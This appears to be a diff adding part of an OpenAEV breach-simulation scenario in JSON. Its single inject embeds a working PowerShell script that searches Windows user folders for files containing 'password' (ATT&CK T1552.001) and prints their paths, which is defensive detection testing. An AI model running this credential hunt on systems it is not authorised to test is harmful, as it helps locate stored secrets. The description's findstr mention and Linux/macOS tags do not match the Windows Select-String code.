+      "inject_description": "On a Windows endpoint, walks the user profiles directory three levels deep and inspects up to 300 document and configuration files under a two-minute time limit, matching the string \"password\" in each. The step prints the path of every matching file and a count of the files scanned and matched; it reports paths only and never prints the matching line content.",
+      "inject_documents": [],
+      "inject_enabled": true,
+      "inject_id": "72175617-8c9c-5d8a-8652-b0c4757127ee",
+      "inject_injector_contract": {
+        "convertedContent": {
+          "config": {
+            "color_dark": "#000000",
+            "color_light": "#000000",
+            "label": {
+              "en": "OpenAEV Implant",
+              "fr": "OpenAEV Implant"
+            },
+            "type": "openaev_implant"
+          },
+          "context": {},
+          "contract_attack_patterns_external_ids": [],
+          "contract_id": "53ff0439-ac34-590a-80b7-3fa917e22fcf",
+          "domains": [
+            {
+              "domain_color": "#389CFF",
+              "domain_id": "ab6ca52b-c631-536f-85e2-dce8d960f3c4",
+              "domain_name": "Endpoint"
+            }
+          ],
+          "fields": [
+            {
+              "argumentType": null,
+              "cardinality": "n",
+              "defaultValue": [],
+              "key": "assets",
+              "label": "Source assets",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": [
+                "asset_groups",
+                "assets"
+              ],
+              "readOnly": false,
+              "type": "asset",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": null,
+              "cardinality": "n",
+              "defaultValue": [],
+              "key": "asset_groups",
+              "label": "Source asset groups",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": [
+                "asset_groups",
+                "assets"
+              ],
+              "readOnly": false,
+              "type": "asset-group",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": null,
+              "cardinality": "1",
+              "choices": [
+                {
+                  "label": "plain-text",
+                  "value": "plain-text"
+                },
+                {
+                  "label": "base64",
+                  "value": "base64"
+                }
+              ],
+              "defaultValue": [
+                "plain-text"
+              ],
+              "key": "obfuscator",
+              "label": "Obfuscators",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": null,
+              "readOnly": false,
+              "type": "choice",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": null,
+              "availableExpectations": [
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": false,
+                  "expectation_name": "Not vulnerable",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "VULNERABILITY"
+                },
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": true,
+                  "expectation_name": "Detection",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "DETECTION"
+                },
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": true,
+                  "expectation_name": "Prevention",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "PREVENTION"
+                }
+              ],
+              "cardinality": "n",
+              "defaultValue": [],
+              "key": "expectations",
+              "label": "Expectations",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": null,
+              "readOnly": false,
+              "type": "expectation",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": "text",
+              "defaultValue": "C:\\Users",
+              "key": "search_root",
+              "label": "search_root",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": true,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": null,
+              "readOnly": false,
+              "type": "text",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": "text",
+              "defaultValue": "300",
+              "key": "max_files",
+              "label": "max_files",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": true,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": null,
+              "readOnly": false,
+              "type": "text",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": "text",
+              "defaultValue": "120",
+              "key": "max_seconds",
+              "label": "max_seconds",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": true,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": null,
+              "readOnly": false,
+              "type": "text",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            }
+          ],
+          "is_atomic_testing": true,
+          "label": {
+            "en": "Hunt passwords in files on Windows",
+            "fr": "Hunt passwords in files on Windows"
+          },
+          "manual": false,
+          "needs_executor": true,
+          "outputs": [],
+          "platforms": [
+            "Windows"
+          ],
+          "variables": [
+            {
+              "cardinality": "1",
+              "children": [
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.id",
+                  "label": "Id of the user in the platform",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.email",
+                  "label": "Email of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.firstname",
+                  "label": "First name of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.lastname",
+                  "label": "Last name of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.lang",
+                  "label": "Language of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.pgpKey",
+                  "label": "PGP key of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.phone",
+                  "label": "Phone number of the user",
+                  "type": "String"
+                }
+              ],
+              "key": "user",
+              "label": "User that will receive the injection",
+              "type": "Object"
+            },
+            {
+              "cardinality": "1",
+              "children": [
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "exercise.id",
+                  "label": "Id of the simulation in the platform",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "exercise.name",
+                  "label": "Name of the simulation",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "exercise.description",
+                  "label": "Description of the simulation",
+                  "type": "String"
+                }
+              ],
+              "key": "exercise",
+              "label": "Exercise of the current injection",
+              "type": "Object"
+            },
+            {
+              "cardinality": "n",
+              "children": [],
+              "key": "teams",
+              "label": "List of team names for the injection",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "player_uri",
+              "label": "Player interface platform link",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "challenges_uri",
+              "label": "Challenges interface platform link",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "scoreboard_uri",
+              "label": "Scoreboard interface platform link",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "lessons_uri",
+              "label": "Lessons learned interface platform link",
+              "type": "String"
+            }
+          ]
+        },
+        "injector_contract_arch": "ALL_ARCHITECTURES",
+        "injector_contract_atomic_testing": true,
+        "injector_contract_attack_patterns": [
+          {
+            "attack_pattern_description": "Adversaries may search local file systems and remote file shares for files containing insecurely stored credentials, such as configuration files holding passwords or files created by users to store their own credentials.",
+            "attack_pattern_external_id": "T1552.001",
+            "attack_pattern_id": "ce3e5177-4bb9-51bf-be47-4f1a992be091",
+            "attack_pattern_kill_chain_phases": [
+              {
+                "phase_description": "The adversary is trying to steal account names and passwords.\n\nCredential Access consists of techniques for stealing credentials like account names and passwords. Techniques used to get credentials include keylogging or credential dumping. Using legitimate credentials can give adversaries access to systems, make them harder to detect, and provide the opportunity to create more accounts to help achieve their goals.",
+                "phase_external_id": "TA0006",
+                "phase_id": "c8a3abd0-16a8-5209-b240-5b23983d5dd7",
+                "phase_kill_chain_name": "mitre-attack",
+                "phase_name": "Credential Access",
+                "phase_order": 7,
+                "phase_shortname": "credential-access",
+                "phase_stix_id": "x-mitre-tactic--2558fd61-8c75-4730-94c4-11926db2a263"
+              }
+            ],
+            "attack_pattern_name": "Credentials In Files"
+          }
+        ],
+        "injector_contract_content": "{\"config\":{\"color_dark\":\"#000000\",\"color_light\":\"#000000\",\"label\":{\"en\":\"OpenAEV Implant\",\"fr\":\"OpenAEV Implant\"},\"type\":\"openaev_implant\"},\"context\":{},\"contract_attack_patterns_external_ids\":[],\"contract_id\":\"53ff0439-ac34-590a-80b7-3fa917e22fcf\",\"domains\":[{\"domain_color\":\"#389CFF\",\"domain_id\":\"ab6ca52b-c631-536f-85e2-dce8d960f3c4\",\"domain_name\":\"Endpoint\"}],\"fields\":[{\"argumentType\":null,\"cardinality\":\"n\",\"defaultValue\":[],\"key\":\"assets\",\"label\":\"Source assets\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":[\"asset_groups\",\"assets\"],\"readOnly\":false,\"type\":\"asset\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":null,\"cardinality\":\"n\",\"defaultValue\":[],\"key\":\"asset_groups\",\"label\":\"Source asset groups\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":[\"asset_groups\",\"assets\"],\"readOnly\":false,\"type\":\"asset-group\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":null,\"cardinality\":\"1\",\"choices\":[{\"label\":\"plain-text\",\"value\":\"plain-text\"},{\"label\":\"base64\",\"value\":\"base64\"}],\"defaultValue\":[\"plain-text\"],\"key\":\"obfuscator\",\"label\":\"Obfuscators\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":null,\"readOnly\":false,\"type\":\"choice\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":null,\"availableExpectations\":[{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":false,\"expectation_name\":\"Not vulnerable\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"VULNERABILITY\"},{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":true,\"expectation_name\":\"Detection\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"DETECTION\"},{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":true,\"expectation_name\":\"Prevention\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"PREVENTION\"}],\"cardinality\":\"n\",\"defaultValue\":[],\"key\":\"expectations\",\"label\":\"Expectations\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":null,\"readOnly\":false,\"type\":\"expectation\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":\"text\",\"defaultValue\":\"C:\\\\Users\",\"key\":\"search_root\",\"label\":\"search_root\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":true,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":null,\"readOnly\":false,\"type\":\"text\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":\"text\",\"defaultValue\":\"300\",\"key\":\"max_files\",\"label\":\"max_files\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":true,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":null,\"readOnly\":false,\"type\":\"text\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":\"text\",\"defaultValue\":\"120\",\"key\":\"max_seconds\",\"label\":\"max_seconds\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":true,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":null,\"readOnly\":false,\"type\":\"text\",\"visibleConditionFields\":null,\"visibleConditionValues\":null}],\"is_atomic_testing\":true,\"label\":{\"en\":\"Hunt passwords in files on Windows\",\"fr\":\"Hunt passwords in files on Windows\"},\"manual\":false,\"needs_executor\":true,\"outputs\":[],\"platforms\":[\"Windows\"],\"variables\":[{\"cardinality\":\"1\",\"children\":[{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.id\",\"label\":\"Id of the user in the platform\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.email\",\"label\":\"Email of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.firstname\",\"label\":\"First name of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.lastname\",\"label\":\"Last name of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.lang\",\"label\":\"Language of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.pgpKey\",\"label\":\"PGP key of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.phone\",\"label\":\"Phone number of the user\",\"type\":\"String\"}],\"key\":\"user\",\"label\":\"User that will receive the injection\",\"type\":\"Object\"},{\"cardinality\":\"1\",\"children\":[{\"cardinality\":\"1\",\"children\":[],\"key\":\"exercise.id\",\"label\":\"Id of the simulation in the platform\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"exercise.name\",\"label\":\"Name of the simulation\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"exercise.description\",\"label\":\"Description of the simulation\",\"type\":\"String\"}],\"key\":\"exercise\",\"label\":\"Exercise of the current injection\",\"type\":\"Object\"},{\"cardinality\":\"n\",\"children\":[],\"key\":\"teams\",\"label\":\"List of team names for the injection\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"player_uri\",\"label\":\"Player interface platform link\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"challenges_uri\",\"label\":\"Challenges interface platform link\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"scoreboard_uri\",\"label\":\"Scoreboard interface platform link\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"lessons_uri\",\"label\":\"Lessons learned interface platform link\",\"type\":\"String\"}]}",
+        "injector_contract_custom": false,
+        "injector_contract_domains": [
+          "ab6ca52b-c631-536f-85e2-dce8d960f3c4"
+        ],
+        "injector_contract_execution_threshold_minutes": null,
+        "injector_contract_external_id": null,
+        "injector_contract_id": "53ff0439-ac34-590a-80b7-3fa917e22fcf",
+        "injector_contract_import_available": false,
+        "injector_contract_injector_type": "openaev_implant",
+        "injector_contract_labels": {
+          "en": "Hunt passwords in files on Windows",
+          "fr": "Hunt passwords in files on Windows"
+        },
+        "injector_contract_manual": false,
+        "injector_contract_needs_executor": true,
+        "injector_contract_payload": {
+          "command_content": "$ErrorActionPreference = 'SilentlyContinue'\n$root = '#{search_root}'\n$maxFiles = [int]'#{max_files}'\n$maxSeconds = [int]'#{max_seconds}'\n\nif (-not (Test-Path -LiteralPath $root)) {\n  Write-Output (\"HUNT_STATUS=NO_ROOT root=\" + $root)\n  exit 0\n}\nWrite-Output (\"HUNT_STATUS=running root=\" + $root + \" max_files=\" + $maxFiles + \" max_seconds=\" + $maxSeconds)\n\n$sw = [System.Diagnostics.Stopwatch]::StartNew()\n$files = @(Get-ChildItem -LiteralPath $root -Recurse -Depth 3 -File -Include *.xml,*.txt,*.doc,*.docx,*.xls,*.xlsx,*.ini,*.cfg,*.conf -ErrorAction SilentlyContinue | Select-Object -First $maxFiles)\nWrite-Output (\"HUNT_FILES_SCANNED=\" + $files.Count)\n\n$hits = 0\nforeach ($f in $files) {\n  if ($sw.Elapsed.TotalSeconds -gt $maxSeconds) {\n    Write-Output 'HUNT_STATUS=TIME_LIMIT_REACHED'\n    break\n  }\n  $m = $null\n  $m = Select-String -LiteralPath $f.FullName -Pattern 'password' -SimpleMatch -List -ErrorAction SilentlyContinue\n  if ($m) {\n    $hits++\n    Write-Output (\"HUNT_MATCH path=\" + $f.FullName)\n  }\n}\n$sw.Stop()\nWrite-Output (\"HUNT_STATUS=done scanned=\" + $files.Count + \" files_with_match=\" + $hits + \" elapsed_s=\" + [int]$sw.Elapsed.TotalSeconds)\nexit 0\n",
+          "command_executor": "psh",
+          "payload_arguments": [
+            {
+              "default_value": "C:\\Users",
+              "description": "Directory tree the hunt walks, depth limited",
+              "key": "search_root",
+              "separator": null,
+              "type": "text"
+            },
+            {
+              "default_value": "300",
+              "description": "Upper bound on files inspected",
+              "key": "max_files",
+              "separator": null,
+              "type": "text"
+            },
+            {
+              "default_value": "120",
+              "description": "Elapsed-time guard so the scan always terminates",
+              "key": "max_seconds",
+              "separator": null,
+              "type": "text"
+            }
+          ],
+          "payload_cleanup_command": null,
+          "payload_cleanup_executor": null,
+          "payload_description": "On a Windows endpoint, searches a bounded set of user document folders for the string \"password\" in text and office-document file types, using findstr and Select-String with a depth limit, a file-count cap and an elapsed-time guard so the scan always terminates. Prints the matching file paths and a summary to the inject output.",
+          "payload_detection_remediations": [],
+          "payload_elevation_required": false,
+          "payload_execution_arch": "ALL_ARCHITECTURES",
+          "payload_expectations": [
+            "DETECTION",
+            "PREVENTION"
+          ],
+          "payload_expected_security_platforms": {},
+          "payload_external_id": "6da45925-b3e8-54b9-8993-fe1577a810b8",
+          "payload_id": "a73355a1-b98c-5cb5-9937-21864326fc39",
+          "payload_name": "Hunt passwords in files on Windows",
+          "payload_output_parsers": [],
+          "payload_platforms": [
+            "Windows"
+          ],
+          "payload_prerequisites": [],
+          "payload_source": "MANUAL",
+          "payload_status": "VERIFIED",
+          "payload_type": "Command"
+        },
+        "injector_contract_payload_status": "VERIFIED",
+        "injector_contract_platforms": [
+          "Windows"
+        ],
+        "injector_contract_providing": [],
+        "injector_contract_tags": [],
+        "injector_contract_vulnerabilities": []
+      },
+      "inject_tags": [],
+      "inject_teams": [],
+      "inject_title": "2. Hunt for passwords left in files on a Windows endpoint"
+    }
+  ],
+  "scenario_organizations": [],
+  "scenario_tags": [
+    {
+      "tag_color": "#8e44ad",
+      "tag_id": "7a923351-9a1d-587f-b27e-a41bd08d482d",
+      "tag_name": "requires:openaev_implant"
+    },
+    {
+      "tag_color": "#10b981",
+      "tag_id": "8cc25b32-6c17-5dbb-b8f6-8f5d37cccf55",
+      "tag_name": "platform:linux"
+    },
+    {
+      "tag_color": "#3b82f6",
+      "tag_id": "9d30b99c-2730-51e4-9a65-2f81cb257d6e",
+      "tag_name": "technique:t1552.001"
+    },
+    {
+      "tag_color": "#10b981",
+      "tag_id": "a0a8c346-d63f-5fbf-a14b-7982ca7a84c9",
+      "tag_name": "platform:macos"
+    },
+    {
+      "tag_color": "#ef4444",
+      "tag_id": "a63088f2-0ad3-564b-99ae-1cc526f3302b",
+      "tag_name": "source:atomic-red-team"
+    },
+    {
+      "tag_color": "#8b5cf6",
+      "tag_id": "f93d7393-477e-55cf-bf94-15f799225726",
+      "tag_name": "executor:sh"
+    }
+  ],
+  "scenario_teams": [],
+  "scenario_users": [],
+  "scenario_variables": []
+}
